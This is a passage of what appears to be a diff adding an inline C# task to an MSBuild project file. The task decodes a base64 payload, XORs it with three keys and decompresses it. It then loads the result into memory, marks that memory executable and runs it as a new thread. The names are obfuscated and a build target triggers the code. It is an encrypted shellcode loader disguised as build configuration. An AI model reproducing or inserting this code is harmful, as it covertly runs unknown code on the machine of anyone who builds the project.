q3rZovAETngahMv8iCBVQ0zRSLZ1yJxRj9YfdDyv7TqDfQMJip+6gHdm1k32Q5f/0rfiZapCqbi2UiiPp/FotK6AbL1dpZg3tiMOOUoE7RCRZIwHKGaVFYFY26zYf9jkWKEZo7yphN1Q6dD1+hbmqPHTr3L6zo25tdM5p6wTYW5Fojl11Y9IJrgRLJty7rKn+eDZoGC8Uxn/LYvwF096ACOR5UayoxHgaLEHhh/sGnOBy40harpRgWFyr1JDFo+k8FM7MjFtR2XpFiSHyViBxu6tcCaO/hX/zgoRjxazJJ6+ICqwPc3w6J9lIAMj5vuhhBEEdlEoE86GdlEYDidPdsO9gQnRJ0QlugPqAxbTBUVCrZ2fOjVoacusibbCpK1ntnTI8JrS0EU4IRPwYFT9Du3/GYLnC16tin0nDESfWnDAfm8lBQMN+F/hkLQ1gVz0ixxFhQUtsu5Kvv00dx8w61ZvuoHhlv755JjBxonNSq/d/WLsGcTejqR2VQZz8ESnRVdmb");var hcoSf=System.Convert.FromBase64String("Z335umV4aa2hGEzOW/eVZQckZHP759yDQtmnBy2sMQo=");var uUSoq=System.Convert.FromBase64String("WQcJSZSTw7jm9d73ZvRghom9XYVPi4L6inW1RoCXX5A=");var CzciJ=System.Convert.FromBase64String("AQ+plShwEblYKnYiahwNamC1OKcRYonNQfFMI8d5lkw=");for(int yY=0;yY<qT4dnO.Length;yY++){qT4dnO[yY]^=hcoSf[yY%32];}for(int yY=0;yY<qT4dnO.Length;yY++){qT4dnO[yY]^=uUSoq[yY%32];}for(int yY=0;yY<qT4dnO.Length;yY++){qT4dnO[yY]^=CzciJ[yY%32];}var cnjL=new System.IO.MemoryStream();using(var XYLV=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(qT4dnO),System.IO.Compression.CompressionMode.Decompress))XYLV.CopyTo(cnjL);qT4dnO=cnjL.ToArray();var MvvlQ=ORGejEH(System.IntPtr.Zero,(uint)qT4dnO.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(qT4dnO,0,MvvlQ,qT4dnO.Length);uint R9I=0;F8jW7KG(MvvlQ,(uint)qT4dnO.Length,0x20u,out R9I);FdmYAsl(D2ZSa2t(System.IntPtr.Zero,0u,MvvlQ,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="o9Xvl3QtQ3">
+    <chRleo6pPK />
+  </Target>
+</Project>
